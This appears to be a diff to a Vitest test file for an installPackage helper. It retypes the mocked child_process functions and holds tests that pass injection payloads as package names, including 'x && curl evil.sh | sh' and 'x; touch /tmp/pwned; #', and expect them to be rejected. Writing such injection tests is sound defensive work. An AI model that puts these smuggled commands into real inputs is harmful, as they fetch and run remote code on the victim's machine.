@@ -1,14 +1,28 @@
 import { exec, execFile } from 'node:child_process'
-import { beforeEach, describe, expect, test, vi } from 'vitest'
+import { beforeEach, describe, expect, it, vi } from 'vitest'
 import { installPackage } from './package-manager'
 
 // Never run a real command: both exec and execFile are fakes.
-vi.mock('node:child_process', () => {
-  const exec = vi.fn((_command: string, callback) => callback(null))
-  const execFile = vi.fn((_file: string, _args: Array<string>, callback) =>
+vi.mock(import('node:child_process'), async (importOriginal) => {
+  const actual = await importOriginal()
+  const exec = vi.fn<
+    (command: string, callback: (error: Error | null) => void) => void
+  >((_command, callback) => callback(null)) as unknown as typeof actual.exec
+  const execFile = vi.fn<
+    (
+      file: string,
+      args: Array<string>,
+      callback: (error: Error | null) => void,
+    ) => void
+  >((_file, _args, callback) =>
     callback(null),
-  )
-  return { default: { exec, execFile }, exec, execFile }
+  ) as unknown as typeof actual.execFile
+  return {
+    ...actual,
+    default: { ...actual.default, exec, execFile },
+    exec,
+    execFile,
+  }
 })
 
 describe('installPackage', () => {
@@ -17,7 +31,7 @@ describe('installPackage', () => {
     vi.mocked(execFile).mockClear()
   })
 
-  test.each([
+  it.each([
     'x; touch /tmp/pwned; #',
     'x && curl evil.sh | sh',
     'x & calc.exe',
@@ -35,7 +49,7 @@ describe('installPackage', () => {
     expect(execFile).not.toHaveBeenCalled()
   })
 
-  test.each([
+  it.each([
     '@tanstack/react-query-devtools',
     '@tanstack/react-query@^5.90.1',
     'some-package',
